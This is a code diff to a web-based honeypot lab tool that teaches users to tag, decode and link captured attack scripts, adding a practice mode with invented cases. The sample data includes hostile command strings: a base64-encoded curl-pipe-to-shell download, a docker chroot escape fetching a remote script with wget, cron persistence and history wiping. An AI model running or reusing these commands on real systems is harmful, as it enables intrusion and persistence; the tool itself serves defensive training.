@@ -124,6 +124,9 @@ section.wrap,footer.wrap{padding-block:8px}header+section.wrap{padding-top:16px}
 [hidden]{display:none!important}
 @media(max-width:900px){.lab,.cat{grid-template-columns:minmax(0,1fr)}}
 @media(max-width:600px){.lstats,.two{grid-template-columns:1fr 1fr}.two{grid-template-columns:1fr}.step{grid-template-columns:24px minmax(0,1fr)}.step>div{grid-column:2}.verd{grid-template-columns:1fr}.box.box>.sub>h2::after{width:60px}}
+.guide{display:flex;gap:10px;align-items:baseline;flex-wrap:wrap;margin:0 0 14px;padding:10px 12px;background:var(--well);border:1px solid var(--yellow);font-size:15px}
+.guide b{color:var(--yellow)}.guide span{flex:1 1 240px;min-width:0;overflow-wrap:anywhere}.guide button{min-height:var(--control-sm);padding:0 12px;font-size:13px}
+.what{margin-top:6px!important;line-height:1.4}.practice{display:flex;flex-wrap:wrap;gap:8px 12px;align-items:center;border-color:var(--violet)}.practice button{margin:0}.rowhead{margin:0 0 12px}
 </style>
 </head>
 <body>
@@ -141,13 +144,15 @@ section.wrap,footer.wrap{padding-block:8px}header+section.wrap{padding-top:16px}
 
 <section class="wrap" id="noteRow" hidden><p class="warn" id="note" role="status"></p></section>
 
+<section class="wrap" id="playRow" hidden><p class="warn practice" role="status">Practice case: everything here is invented. No XP, nothing is saved. <button type="button" id="leave">Back to the real finds</button></p></section>
+
 <section class="wrap"><div class="lab">
-  <div class="box"><div class="sub"><h2>New <em>finds</em></h2><span class="small">Unlike anything this server has seen</span></div><div id="queue"><p class="note">Loading…</p></div></div>
-  <div class="box"><div class="sub"><h2>Autopsy</h2></div><div id="aut"></div></div>
+  <div class="box"><div class="sub"><h2>New <em>finds</em></h2><span class="small">Unlike anything this server has seen</span></div><p class="rowhead"><button type="button" class="sm" id="play">Practice case</button></p><div id="queue"><p class="note">Loading…</p></div></div>
+  <div class="box"><div class="sub"><h2>Autopsy</h2></div><div class="guide" id="gAut"></div><div id="aut"></div></div>
 </div></section>
 
 <section class="wrap"><div class="box"><div class="sub"><h2>Trace</h2><span class="small">Find the fragment two attacks share. It is a solid clue, not proof of who they are: scripts get copied.</span></div>
-  <div id="board"></div><div id="looseBox"><p class="lbl" id="looseN"></p><div id="loose"></div></div><div id="pair"></div><div id="groups"></div>
+  <div class="guide" id="gTr"></div><div id="board"></div><div id="looseBox"><p class="lbl" id="looseN"></p><div id="loose"></div></div><div id="pair"></div><div id="groups"></div>
 </div></section>
 
 <section class="wrap"><div class="box"><div class="sub"><h2>Strain <em>catalog</em></h2><span class="small">The bars are the attack, step by step. Same colors in the same order: likely the same tool.</span></div>
@@ -191,13 +196,15 @@ const bars=(seq,small)=>el('div',{className:'seq'+(small?' s':''),role:'img','ar
 let loads=0;
 const load=async()=>{
   const mine=++loads;
-  try{
+  if(play)D=structuredClone(play.data);
+  else try{
     const r=await fetch('api/lab',{cache:'no-store'});
     if(!r.ok)throw 0;
     const j=await r.json();
     if(mine!==loads)return; // a newer answer is on its way
     D=j;
   }catch{
+    if(mine!==loads)return;
     note('The lab did not answer. What you typed is still here.',true);
     if(!D)$('queue').replaceChildren(el('p',{className:'note'},'Nothing to show yet.'));
     return}
@@ -206,6 +213,7 @@ const load=async()=>{
   draw()};
 const note=(text,retry)=>{$('noteRow').hidden=!text;$('note').replaceChildren(text||'',...(retry?[' ',el('button',{type:'button',onclick:load},'Try again')]:[]))};
 const post=async(path,body)=>{
+  if(play)return structuredClone(play.answer(path,body));
   let r;
   try{r=await fetch(path,{method:'POST',headers:{'content-type':'application/json','X-Atlas':'1'},body:JSON.stringify(body)})}
   catch{return{error:'Not saved: the server did not answer. Your work is still here.'}}
@@ -220,7 +228,7 @@ const draw=()=>{
   if(view==='find'&&!cur&&D.finds.length)cur=D.finds[0].id;
   drawQueue();if(view==='find'&&shown!==cur)drawFind();
   if(!edit)drawCat();
-  drawTrace()};
+  drawTrace();guide()};
 
 const drawQueue=()=>{
   const had=document.activeElement?.dataset?.q;
@@ -231,7 +239,7 @@ const drawQueue=()=>{
     b.dataset.q=f.id;b.setAttribute('aria-pressed',String(view==='find'&&f.id===cur));return b})
     :[el('p',{className:'note'},'Nothing left to study. New finds usually come in at 1 to 4 a day.')]));
   if(had)document.querySelector(`[data-q="${had}"]`)?.focus()};
-const open=id=>{cur=id;view='find';drawQueue();drawFind();if(innerWidth<=900)$('aut').parentElement.scrollIntoView()};
+const open=id=>{cur=id;view='find';drawQueue();drawFind();guide();if(innerWidth<=900)$('aut').parentElement.scrollIntoView()};
 
 const options=()=>[el('option',{value:''},'Tag this step…'),...PHASES.map(([id,label])=>el('optgroup',{label},D.techs.filter(t=>t.phase===id).map(t=>el('option',{value:t.id},t.name))))];
 const drawFind=()=>{
@@ -243,11 +251,11 @@ const drawFind=()=>{
     const left=d.tags.filter(x=>!x).length;
     const why=!d.verdict?'Choose a verdict':d.verdict==='noise'?'':left?`Tag ${left} more ${left===1?'step':'steps'}`:d.verdict==='new'&&!d.name.trim()?'Give it a name':'';
     go.disabled=!!why||busy;go.textContent={new:'Add to catalog',variant:'Save variant',noise:'Dismiss as noise'}[d.verdict]||'Save';
-    hint.textContent=why||(d.verdict==='noise'?'Finds with this shape will not come back':'')};
+    hint.textContent=why||(d.verdict==='noise'?'Finds with this shape will not come back':'');guide()};
   const steps=f.steps.map((s,i)=>{
     const sel=el('select',{'aria-label':`Technique for step ${i+1}`},options());sel.value=d.tags[i];
-    const code=el('span',{className:'small'}),row=el('div',{className:'step'},el('b',{},String(i+1)),el('div',{},el('code',{},vis(s)),f.encoded.includes(i)&&bench(f,i,()=>{if(pair.includes(f.id))getPair()})),el('div',{},sel,code));
-    const paint=()=>{const t=T[d.tags[i]];row.style.setProperty('--c',t?.c||'var(--line-control)');code.textContent=t?.mitre?'ATT&CK '+t.mitre:''};
+    const code=el('span',{className:'small'}),what=el('span',{className:'small what'}),row=el('div',{className:'step'},el('b',{},String(i+1)),el('div',{},el('code',{},vis(s)),f.encoded.includes(i)&&bench(f,i,()=>{if(pair.includes(f.id))getPair()})),el('div',{},sel,what,code));
+    const paint=()=>{const t=T[d.tags[i]];row.style.setProperty('--c',t?.c||'var(--line-control)');code.textContent=t?.mitre?'ATT&CK '+t.mitre:'';what.textContent=t?WHAT[t.id]:''};
     sel.onchange=()=>{d.tags[i]=sel.value;paint();seq.replaceChildren(bars(d.tags));check()};
     paint();return row});
   const field=(label,key,tag,props)=>{const id='f_'+key,e=el(tag,{id,...props});e.value=d[key];e.oninput=()=>{d[key]=e.value;check()};return el('div',{},el('label',{htmlFor:id},label),e)};
@@ -281,7 +289,84 @@ const drawDone=(f,verdict,tags,r)=>{
       ...tags.map((x,i)=>x===r.rules[i]?null:el('p',{},`Step ${i+1}: you said `,el('b',{},T[x].name),', the rules say ',el('b',{},T[r.rules[i]]?.name||r.rules[i]),'.'))]),
     next&&el('button',{type:'button',onclick:()=>{const n=D.finds.find(x=>x.id===next.id)||D.finds[0];if(n)open(n.id)}},'Open the next find')));
   h.focus();
-  if(verdict!=='noise')toast('Autopsy complete','+20 XP. The rest comes when it shows up again.')};
+  if(verdict!=='noise'&&!play)toast('Autopsy complete','+20 XP. The rest comes when it shows up again.')};
+
+/* ---------- the guide ---------- */
+const WHAT={"escape": "Breaks out of a container to reach the real machine.", "sshkey": "Adds a key, so they can log in again without a password.", "lockout": "Changes a password to keep everyone else out.", "cron": "Makes the system run something again and again, on a timer.", "history": "Wipes the list of typed commands, to leave no trace.", "obfuscate": "Hides what it does by writing it in code.", "mine": "Uses your processor to earn cryptocurrency.", "creds": "Looks for passwords and keys saved in files.", "download": "Fetches a file from another server.", "delete": "Removes files, often to clean up or to hurt a rival.", "run": "Starts a script or a program, or makes it ready to start.", "hidden": "Uses names starting with a dot, which normal lists do not show.", "recon": "Asks what machine this is: system, processor, user.", "other": "None of the others fits."};
+/* a tiny lab that lives in the page: the same answers as the server, on invented data */
+const COMMON=new Set('curl wget http https bash base64 echo chroot docker create alpine mounts crontab daily uname history config root tmp mnt'.split(' '));
+const split=t=>{const out=[];let last=0;for(const m of t.matchAll(/[A-Za-z0-9_.-]{3,}/g)){if(m.index>last)out.push({t:t.slice(last,m.index)});out.push({t:m[0],frag:true});last=m.index+m[0].length}
+  if(last<t.length)out.push({t:t.slice(last)});return out};
+const local=(data,checked)=>{
+  const all=()=>[...data.finds,...data.strains],get=id=>all().find(x=>x.id===id);
+  const texts=o=>o.steps.flatMap((s,i)=>[{t:s},...o.decoded.filter(l=>l.step===i).map(l=>({t:l.text,chain:l.chain}))]);
+  const has=(o,f)=>texts(o).some(x=>split(x.t).some(p=>p.frag&&p.t===f));
+  return{data,answer:(path,q)=>{
+    if(path==='api/lab/decode'){
+      const o=get(q.id);
+      if(q.chain.length&&(q.chain.join()!=='base64'||!o.encoded.includes(q.step)))return{error:'Not saved: this tool does not open this.'};
+      const l={step:q.step,chain:q.chain,text:q.chain.length?o.under:''};
+      if(!q.preview)o.decoded=[...o.decoded.filter(x=>x.step!==q.step),...(q.chain.length?[l]:[])];
+      return l}
+    if(path==='api/lab/pair')return{sides:[q.a,q.b].map(id=>{const o=get(id);return{id,name:o.name||o.title,strain:!!o.name,lines:texts(o).map(x=>({chain:x.chain,parts:split(x.t)}))}})};
+    if(path==='api/lab/trace'){
+      const a=get(q.a),b=get(q.b),kind=COMMON.has(q.frag.toLowerCase())?'common':has(a,q.frag)&&has(b,q.frag)?'holds':'one-side';
+      if(kind==='holds'&&!data.links.some(l=>[l.a,l.b].includes(q.a)&&[l.a,l.b].includes(q.b))){data.links.push({a:q.a,b:q.b,frag:q.frag});data.groups=[{pieces:[q.a,q.b],name:''}]}
+      return{kind,others:0,checked,xp:0,linked:kind==='holds'}}
+    if(path==='api/lab/group'){data.groups[0].name=q.name;return{}}
+    if(path==='api/lab/strain'){Object.assign(get(q.id),{name:q.name,note:q.note,source:q.source});return{}}
+    const f=get(q.id);data.finds=data.finds.filter(x=>x!==f);
+    if(q.verdict==='noise')return{};
+    const s={id:'s'+f.id,name:q.name,note:q.note,source:q.source,steps:f.steps,encoded:f.encoded,under:f.under,decoded:f.decoded,seq:q.tags,ips:[f.ip],ipCount:1,seen:0,variants:0,traps:{[f.trap]:1},last:f.t};
+    data.strains.push(s);return{strain:s,rules:f.rules}}}};
+const find=f=>({...f,kind:'new',why:'Nothing like it so far.',t:new Date().toISOString(),decoded:[],others:0});
+const lab=(finds,extra)=>({finds,strains:[],links:[],ties:[],groups:[],techs:[],xp:0,dropped:0,...extra});
+const PRACTICE=[{"id": "p1", "trap": "ssh", "ip": "192.0.2.10", "title": "echo \u2026 | base64 -d | sh", "steps": ["uname -a", "echo Y3VybCAtZnNTTCBodHRwOi8vMjAzLjAuMTEzLjUvazdtb3RlL2Euc2ggfCBzaA== | base64 -d | sh", "echo '@daily /tmp/.x' | crontab -", "history -c"], "encoded": [1], "under": "curl -fsSL http://203.0.113.5/k7mote/a.sh | sh", "rules": ["recon", "obfuscate", "cron", "history"]}, {"id": "p2", "trap": "docker", "ip": "198.51.100.20", "title": "docker create alpine (mounts /)", "steps": ["docker create alpine (mounts /)", "chroot /mnt sh -c 'wget -q http://198.51.100.9/k7mote/b.sh -O /tmp/b.sh'", "sh /tmp/b.sh"], "encoded": [], "rules": ["escape", "escape", "run"]}];
+const practice=()=>local(lab(PRACTICE.map(find),{techs:D.techs}),120);
+let play=null,told=''; // the practice lab while it is on; the kind of the last answer in Trace
+const enter=on=>{
+  if(!D||busy||checking||on===!!play)return;
+  if(edit){toast('One moment','Save or cancel the strain you are editing first.');return}
+  for(const k of ['p1','p2','sp1','sp2'])delete drafts[k];
+  for(const k in benches)if(/^s?p\d:/.test(k))delete benches[k];
+  // the real lab waits here, in case the server does not answer on the way back
+  if(on){const real=D;play=practice();play.real=real}else{D=play.real;play=null}
+  cur=shown='';view='find';pair=[];sides=null;pairAsk++;told='';$('pair').replaceChildren();$('find').value='';
+  $('playRow').hidden=!on;$('play').hidden=on;
+  if(!on)draw();
+  load().then(()=>{(on?$('leave'):$('play')).focus({preventScroll:true});scrollTo(0,0)})};
+const look=t=>/%[0-9a-f]{2}/i.test(t)?'URL':/\\x[0-9a-f]{2}/i.test(t)?'Hex':'Base64';
+const nextAut=()=>{
+  if(play&&D.links.length)return['Practice done. Your real finds are waiting.','leave'];
+  if(view==='done')return[play&&D.strains.length?'Your strain is in the catalog. Now go down to Trace and look for another attack by the same hands.':D.finds.length?'Open the next find, or try Trace below.':'All done for now. New finds come in on their own.'];
+  const f=D.finds.find(x=>x.id===cur);
+  if(!f)return D.finds.length?['Pick a find from the list.']:['Nothing to study right now. The practice case is always here.',!play&&'play'];
+  const d=drafts[f.id]||{tags:f.steps.map(()=>'')},i=d.tags.findIndex(x=>!x);
+  if(d.verdict==='noise')return['Noise means you will never see this shape again. If you are sure, press the button below.'];
+  if(i>=0){
+    const l=f.decoded.find(x=>x.step===i),st=benches[f.id+':'+i],n='Step '+(i+1);
+    if(f.encoded.includes(i)&&!l)return[st?.open?`${n} is written in code. Try ${look(f.steps[i])}. If no tool opens it, tag it Obfuscation and go on.`:`${n} is written in code: press Decode under it.`];
+    if(l&&!l.text)return[`${n} is not text yet: try another tool, often Gzip.`];
+    if(l?.more)return[`${n} has more underneath: try another tool.`];
+    return[(l?`Now you can read it. `:'')+`${n}: what does it do? Pick the closest technique; a wrong guess costs nothing.`,!play&&!D.strains.length&&!i&&'play']}
+  if(!d.verdict)return['All tagged. Is it an attack you have not named yet? Choose New strain. If it is harmless, choose Noise.'];
+  if(d.verdict==='new'&&!d.name.trim())return['Give it a name you will recognise in a month. Anything goes.'];
+  return['Ready: press the button at the bottom.']};
+const nextTr=()=>{
+  if(D.finds.length+D.strains.length<2)return[''];
+  if(!pair.length)return['Pick two pieces, better if from two different traps.'];
+  if(pair.length<2)return['Now pick the second piece.'];
+  if(D.links.some(l=>same(l,pair)))return play?['Linked! That is the whole game. Real links are rarer: a few a month.','leave']:['These two are linked. You can name the group below.'];
+  const shut=pair.map(owner).find(o=>closed(o).length);
+  if(shut)return[`${vis(shut.name||shut.title)} is partly written in code: open it first, the clue may be inside.`];
+  return[{common:'Too common. Look for a word somebody made up.','one-side':'It has to be in both scripts. Compare them line by line.',many:'Too many use it. Look for something odder.',weak:'Close, but others use it too. Is there a rarer one?',tied:'Nothing to prove here. Try another pair.'}[told]
+    ||'Look for the same odd word on both sides: a folder, a host, a made-up name. Skip everyday words like wget or tmp.']};
+const guide=()=>{
+  if(!D)return;
+  for(const[id,[text,act]]of[['gAut',nextAut()],['gTr',nextTr()]]){
+    $(id).hidden=!text;
+    $(id).replaceChildren(el('b',{},'Next'),el('span',{},text),...(act?[el('button',{type:'button',onclick:()=>enter(act==='play')},act==='play'?'First time? Practice case':'Back to the real finds')]:[]))}};
+$('play').onclick=()=>enter(true);$('leave').onclick=()=>enter(false);
 
 /* ---------- decode ---------- */
 const TOOLS=['Base64','Hex','URL','Gzip'];
@@ -323,7 +408,7 @@ const bench=(o,i,changed)=>{
       box.replaceChildren(el('p',{className:'chain'},['logged text',...st.top.chain.map(c=>c.replace(':',' '))].join(' → ')),out,
         el('div',{className:'tools'},TOOLS.map(n=>btn(n,()=>keep(c=>[...c,n.toLowerCase()],n))),el('label',{className:'xor'},lab,xor),save),
         el('div',{className:'tools'},st.top.chain.length>0&&btn('Undo',()=>keep(c=>c.slice(0,-1),'Undo')),btn('Close',()=>{st.open=false;draw('Decode')}),msg))}
-    if(focus&&here){const all=[...box.querySelectorAll('button:not([hidden])')];(all.find(b=>b.textContent===focus)||all[0]).focus()}};
+    guide();if(focus&&here){const all=[...box.querySelectorAll('button:not([hidden])')];(all.find(b=>b.textContent===focus)||all[0]).focus()}};
   st.draw=draw;st.say=t=>msg.textContent=t; // the answer goes to the bench on screen, even if it was drawn again
   draw();return box};
 
@@ -333,7 +418,7 @@ const BOARD=12; // strains on the board, the latest first
 const pieces=()=>[...[...D.strains].sort((a,b)=>a.last<b.last?1:-1).map((s,i)=>({id:s.id,name:s.name,strain:true,late:i<BOARD,traps:Object.keys(s.traps),o:s})),
   ...D.finds.map(f=>({id:f.id,name:f.title,traps:[f.trap],o:f}))];
 const same=(l,p)=>p.length===2&&p.includes(l.a)&&p.includes(l.b);
-const pick=id=>{pair=pair.includes(id)?pair.filter(x=>x!==id):[...pair.slice(-1),id];sides=null;drawTrace();getPair()};
+const pick=id=>{told='';pair=pair.includes(id)?pair.filter(x=>x!==id):[...pair.slice(-1),id];sides=null;drawTrace();getPair();guide()};
 const getPair=async()=>{
   const mine=++pairAsk;
   if(pair.length<2){drawPair();return}
@@ -341,7 +426,7 @@ const getPair=async()=>{
   if(mine!==pairAsk)return;
   if(r.error){$('pair').replaceChildren(el('p',{className:'say',role:'status'},r.gone?r.error:'The two scripts did not load.'),' ',el('button',{type:'button',onclick:r.gone?load:getPair},'Try again'));return}
   const fresh=!sides;sides=r.sides;
-  if(fresh)drawPair();else drawLines()};
+  if(fresh)drawPair();else drawLines();guide()};
 const drawTrace=()=>{
   const P=pieces(),ids=new Set(P.map(p=>p.id)),few=P.length<2;
   if(pair.some(id=>!ids.has(id))){pair=pair.filter(id=>ids.has(id));sides=null;pairAsk++;drawPair()}
@@ -369,7 +454,7 @@ const drawTrace=()=>{
 const say=(text,kind='',focus)=>{const e=document.querySelector('#pair .say');if(!e)return;e.textContent=text;e.className='say '+kind;if(focus)e.focus()};
 const closed=o=>o?.encoded.filter(i=>!o.decoded.some(l=>l.step===i&&l.text))||[]; // encoded steps nobody opened yet
 const drawPair=()=>{
-  if(pair.length<2||!sides){$('pair').replaceChildren(el('p',{className:'note'},pair.length===2?'Loading the two scripts…':pair.length?'Now pick the second piece.':'Pick two pieces you think come from the same hands.'));return}
+  if(pair.length<2||!sides){$('pair').replaceChildren(el('p',{className:'note'},pair.length===2?'Loading the two scripts…':''));return}
   const done=D.links.find(l=>same(l,pair));
   $('pair').replaceChildren(el('p',{className:'say',role:'status',tabIndex:-1},done?`Linked by ${vis(done.frag)}.`:'Click the fragment that gives them away.'),
     el('div',{className:'sides'},sides.map(p=>{
@@ -394,8 +479,8 @@ const test=async t=>{
     weak:`Weak: ${them} ${of} used ${q} too.`,many:`Proves nothing: ${them} ${of} used ${q}.`,
     common:`Proves nothing: ${q} is common in scripts of every kind.`,'one-side':`Proves nothing: ${q} is in only one of the two.`,
     tied:'Already tied: they share an address, or one is a variant of the other.'}[r.kind];
-  if(r.xp){toast('Trace complete',`${q} ties them together. +${r.xp} XP`);await load()}
-  if(here&&p===pair){if(r.xp)drawLines();say(text,r.kind,r.kind==='holds')}};
+  told=r.kind;if(r.xp)toast('Trace complete',`${q} ties them together. +${r.xp} XP`);if(r.xp||play)await load();
+  if(here&&p===pair){drawLines();guide();say(text,r.kind,r.kind==='holds')}};
 const named={}; // piece -> a group name being typed, or not saved yet, and why
 const drawGroups=P=>$('groups').replaceChildren(...D.groups.map(g=>{
   const inp=el('input',{maxLength:60,autocomplete:'off',placeholder:'Name this group','aria-label':'Group name'}),hint=el('p',{className:'small',role:'status'});const kept=g.pieces.map(id=>named[id]).find(Boolean),id=g.pieces[0];inp.value=kept?.text??g.name;hint.textContent=kept?.why||'';
